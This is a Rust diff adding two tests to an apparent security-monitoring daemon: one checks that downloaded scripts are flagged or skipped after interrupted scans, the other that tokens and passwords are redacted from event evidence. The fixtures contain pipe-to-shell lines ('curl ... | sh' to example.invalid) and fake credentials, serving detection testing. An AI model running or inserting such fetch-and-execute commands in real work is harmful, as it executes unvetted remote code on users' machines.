@@ -1052,3 +1052,98 @@ fn running_rows_to_review_enter_the_timeline_once_and_again_when_a_known_one_cha
         .evidence
         .contains("Changed: Frames: added IPv4 (0x0800)"));
 }
+
+#[test]
+fn a_download_whose_check_never_finished_twice_is_recorded_not_retried() {
+    use std::os::unix::fs::MetadataExt;
+    let w = world();
+    let dir = tempfile::tempdir().unwrap();
+    let downloads = dir.path().join("Downloads");
+    std::fs::create_dir(&downloads).unwrap();
+    let mut source = Downloads::new(downloads.clone(), crate::runner::cancel()).settle_after(0);
+    run(&w, &mut source, crate::model::now()).unwrap();
+    let path = downloads.join("setup.sh");
+    std::fs::write(
+        &path,
+        "#!/bin/sh\ncurl -fsSL https://example.invalid/x | sh\n",
+    )
+    .unwrap();
+    let m = std::fs::symlink_metadata(&path).unwrap();
+    let contents = format!("{}:{}:{}:{}", m.dev(), m.ino(), m.size(), m.ctime());
+    // The daemon started checking this file twice and stopped both times.
+    w.db.set_setting("attempt.downloads", &format!("2 {contents}"))
+        .unwrap();
+    let (events, _) = run(&w, &mut source, crate::model::now()).unwrap();
+    assert_eq!(events.len(), 1, "{events:?}");
+    assert!(
+        events[0].summary.ends_with("incomplete"),
+        "{}",
+        events[0].summary
+    );
+    let Some(Link::Report { id }) = &events[0].link else {
+        panic!("no report: {:?}", events[0]);
+    };
+    let r = w.store.report(id).unwrap();
+    assert!(r.findings.is_empty());
+    assert!(r.coverage.skipped[0].detail.contains("stopped 2 times"));
+    // The marker is cleared, so the file can be inspected again by hand, and a
+    // check that died only once is tried again.
+    assert_eq!(
+        w.db.setting("attempt.downloads").unwrap().as_deref(),
+        Some("")
+    );
+    let other = downloads.join("other.sh");
+    std::fs::write(
+        &other,
+        "#!/bin/sh\ncurl -fsSL https://example.invalid/y | sh\n",
+    )
+    .unwrap();
+    let m = std::fs::symlink_metadata(&other).unwrap();
+    let contents = format!("{}:{}:{}:{}", m.dev(), m.ino(), m.size(), m.ctime());
+    w.db.set_setting("attempt.downloads", &format!("1 {contents}"))
+        .unwrap();
+    let (events, _) = run(&w, &mut source, crate::model::now()).unwrap();
+    assert_eq!(events.len(), 1, "{events:?}");
+    assert_eq!(events[0].rule.as_deref(), Some("shell.execute-download"));
+}
+
+#[test]
+fn timeline_evidence_is_stored_and_sent_without_secrets() {
+    // P2-6: event evidence is "cleaned like report evidence", and cleaning now
+    // redacts, both in the database and in what the daemon sends.
+    let w = world();
+    let token = format!("ghp_{}", "Z".repeat(36));
+    let e = w
+        .db
+        .record(&Observation {
+            at: 1,
+            source: SourceId::Canary,
+            key: "canary:test".into(),
+            rule: Some("canary.event".into()),
+            severity: Severity::High,
+            summary: format!("Read by curl -H 'Authorization: token {token}'"),
+            evidence: format!("By curl (pid 7): curl -u admin:hunter2pass https://x.example/?access_token={token}"),
+            link: None,
+        })
+        .unwrap();
+    for text in [&e.summary, &e.evidence, &serde_json::to_string(&e).unwrap()] {
+        assert!(
+            !text.contains(&token) && !text.contains("hunter2pass"),
+            "{text}"
+        );
+    }
+    assert!(
+        e.evidence.contains("curl -u admin:[redacted 11 chars]"),
+        "{}",
+        e.evidence
+    );
+    let stored =
+        w.db.events(&crate::store::db::EventQuery {
+            limit: 10,
+            ..Default::default()
+        })
+        .unwrap();
+    assert!(stored
+        .iter()
+        .all(|s| !s.evidence.contains(&token) && !s.summary.contains(&token)));
+}
